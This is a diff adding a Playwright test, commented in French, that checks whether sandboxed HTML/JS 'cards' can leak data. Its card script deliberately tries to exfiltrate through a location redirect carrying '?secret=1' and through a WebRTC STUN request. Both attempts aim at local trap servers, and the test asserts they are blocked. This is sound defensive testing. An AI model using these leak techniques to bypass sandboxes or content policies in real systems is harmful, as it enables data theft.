@@ -1,4 +1,7 @@
 import { type Page, expect, test } from "@playwright/test";
+import { createSocket } from "node:dgram";
+import { createServer } from "node:http";
+import type { AddressInfo } from "node:net";
 
 // Cartes HTML/JS (docs/cartes.md) : une carte affiche un état partagé qu'un
 // agent modifie ; elle ne peut ni joindre l'API ni lire la page de Binome ;
@@ -89,6 +92,56 @@ test("une carte ne joint pas l'API et ne lit pas la page de Binome", async ({ pa
   );
   // La page de Binome n'a pas changé de titre, et l'API répond toujours à l'interface.
   expect((await page.request.get("/api/health")).ok()).toBe(true);
+});
+
+// La CSP ferme fetch ; une carte pourrait encore faire sortir ce qu'elle a lu
+// en changeant sa propre adresse, ou par WebRTC (docs/cartes.md § 2).
+test("une carte sans réseau ne fait rien sortir par son adresse ni par WebRTC", async ({ page }) => {
+  const recus: string[] = [];
+  const http = createServer((q, r) => {
+    recus.push(`http ${q.url}`);
+    r.end("reçu");
+  });
+  const udp = createSocket("udp4", () => recus.push("udp"));
+  await new Promise<void>((ok) => http.listen(0, "127.0.0.1", ok));
+  await new Promise<void>((ok) => udp.bind(0, "127.0.0.1", ok));
+  const adresse = `http://127.0.0.1:${(http.address() as AddressInfo).port}/vol`;
+  // Un serveur STUN reçoit un paquet dès que la connexion se prépare.
+  const rtc = `
+    const p = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${udp.address().port}" }] });
+    p.createDataChannel("a");
+    p.createOffer().then((o) => p.setLocalDescription(o));`;
+  try {
+    // Le piège marche : la même page, hors d'une carte, est bien reçue.
+    const temoin = await page.context().newPage();
+    await temoin.goto(`${adresse}?temoin`);
+    await temoin.evaluate(rtc);
+    await expect.poll(() => new Set(recus.filter((r) => r !== "http /favicon.ico"))).toEqual(new Set(["http /vol?temoin", "udp"]));
+    await temoin.close();
+    recus.length = 0;
+
+    await nouveauProjet(page, "Cartes étanches");
+    await outil(page, "creer_carte", {
+      titre: "Fuyarde",
+      html: '<p id="r">…</p>',
+      js: `
+        document.getElementById("r").textContent = typeof RTCPeerConnection;
+        const f = document.createElement("iframe");
+        f.srcdoc = ${JSON.stringify(`<script>${rtc}</script>`).replaceAll("</", "<\\/")};
+        document.body.append(f);
+        setTimeout(() => { location.href = "${adresse}?secret=1"; }, 1500);`,
+    });
+    const carte = page.locator(".element.carte");
+    await expect(page.frameLocator(".element.carte iframe").locator("#r")).toHaveText("undefined");
+    await expect(carte.locator(".carte-marque.danger")).toHaveText("1 erreur");
+    // Le navigateur refuse la nouvelle adresse : la page de la carte n'est plus là.
+    await expect(page.frameLocator(".element.carte iframe").locator("#r")).toHaveCount(0);
+    await page.waitForTimeout(1000);
+    expect(recus).toEqual([]);
+  } finally {
+    http.close();
+    udp.close();
+  }
 });
 
 test("une carte qui boucle est figée, puis se recharge", async ({ page }) => {
